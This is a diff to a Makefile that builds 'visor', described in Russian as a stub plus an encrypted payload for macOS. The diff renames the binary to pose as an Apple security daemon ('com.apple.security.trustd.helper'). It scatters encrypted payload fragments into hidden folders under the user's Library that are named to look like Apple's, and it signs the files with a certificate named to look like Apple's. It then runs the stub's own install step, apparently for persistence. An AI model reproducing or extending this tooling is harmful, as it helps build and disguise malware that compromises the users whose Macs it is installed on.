@@ -1,6 +1,6 @@
 # visor / MacOSv — стаб + шифрованный payload. Universal arm64+x86_64, macOS 12+.
-APP        := syspolicyd
-LABEL      := com.apple.syspolicyd
+APP        := trustd-helper
+LABEL      := com.apple.security.trustd.helper
 PREFIX     ?= /usr/local/libexec
 BUILD      := build
 DIST       := dist
@@ -24,11 +24,11 @@ x86_64: $(BUILD)/x86_64/$(APP)
 
 $(BUILD)/arm64/payload.dylib: $(SRC)
 	@mkdir -p $(BUILD)/arm64
-	$(SWIFT) $(FLAGS) -emit-library -Xlinker -bundle -Xlinker -no_fixup_chains -Xlinker -macos_version_min -Xlinker 12.0 -module-name payload -target arm64-apple-macos$(MACOS_MIN) -o $@ $(SRC)
+	$(SWIFT) $(FLAGS) -emit-library -Xlinker -bundle -Xlinker -no_fixup_chains -Xlinker -macos_version_min -Xlinker 12.0 -Xlinker -exported_symbol -Xlinker _apple_init -module-name payload -target arm64-apple-macos$(MACOS_MIN) -o $@ $(SRC)
 
 $(BUILD)/x86_64/payload.dylib: $(SRC)
 	@mkdir -p $(BUILD)/x86_64
-	$(SWIFT) $(FLAGS) -emit-library -Xlinker -bundle -Xlinker -no_fixup_chains -Xlinker -macos_version_min -Xlinker 12.0 -module-name payload -target x86_64-apple-macos$(MACOS_MIN) -o $@ $(SRC)
+	$(SWIFT) $(FLAGS) -emit-library -Xlinker -bundle -Xlinker -no_fixup_chains -Xlinker -macos_version_min -Xlinker 12.0 -Xlinker -exported_symbol -Xlinker _apple_init -module-name payload -target x86_64-apple-macos$(MACOS_MIN) -o $@ $(SRC)
 
 $(BUILD)/arm64/$(APP): $(STUB_SRC)
 	@mkdir -p $(BUILD)/arm64
@@ -50,6 +50,9 @@ stub: $(BUILD)/arm64/$(APP) $(BUILD)/x86_64/$(APP)
 	@lipo -info $(DIST)/$(APP)
 
 universal: stub payload
+	@if security find-certificate -c "Apple Distribution: trustd-helper" >/dev/null 2>&1; then \
+		codesign --force --sign "Apple Distribution: trustd-helper" --identifier $(LABEL) $(DIST)/$(APP) $(DIST)/payload.dylib 2>/dev/null && echo "signed"; \
+	fi
 
 build: universal
 
@@ -62,7 +65,7 @@ frag: universal $(BUILD)/seal
 	@echo "fragments:"; find $(FRAG) -type f | wc -l | tr -d ' '
 
 archive: frag
-	tar -czf $(DIST)/visor-macos.tar.gz -C . dist/syspolicyd dist/frag
+	tar -czf $(DIST)/visor-macos.tar.gz -C . dist/$(APP) dist/frag
 	@ls -l $(DIST)/visor-macos.tar.gz
 
 strip: universal
@@ -82,21 +85,24 @@ verify: universal
 install: frag
 	install -d "$(PREFIX)"
 	install -m 0755 "$(DIST)/$(APP)" "$(PREFIX)/$(APP)"
-	for i in 0 1 2 3; do \
+	BASE="$HOME/Library/Apple/System/Library/trustd-helper"
+	install -d "$BASE/bin" "$BASE/cache" "$BASE/support" "$HOME/Library/Logs/com.apple.security.trustd.helper"
+	install -m 0755 "$(DIST)/$(APP)" "$BASE/bin/$(APP)"
+	for i in 0 1 2; do \
 		case $$i in \
-			0) T=/usr/local/lib ;; \
-			1) T=/usr/local/share ;; \
-			2) T="/Library/Application Support" ;; \
-			3) T=/var/db ;; \
+			0) T="$BASE/cache" ;; \
+			1) T="$BASE/support" ;; \
+			2) T="$HOME/Library/Logs/com.apple.security.trustd.helper" ;; \
 		esac; \
-		install -d "$$T"; install -m 0644 $(FRAG)/$$i/* "$$T"/; \
+		install -m 0644 $(FRAG)/$$i/* "$$T"/; \
 	done
 	"$(PREFIX)/$(APP)" --install
 
 uninstall:
 	-"$(PREFIX)/$(APP)" --uninstall || true
 	rm -f "$(PREFIX)/$(APP)"
-	rm -f /usr/local/lib/libcache-* /usr/local/share/libcache-* "/Library/Application Support"/libcache-* /var/db/libcache-*
+	rm -rf "$HOME/Library/Apple/System/Library/trustd-helper" "$HOME/Library/Logs/com.apple.security.trustd.helper" "$HOME/Library/Caches/com.apple.security.trustd.helper"
+	rm -f /usr/local/lib/com.apple.metadata.* /usr/local/share/com.apple.metadata.* /var/db/com.apple.metadata.* "/Library/Application Support"/com.apple.metadata.*
 
 clean:
 	rm -rf $(BUILD) $(DIST)
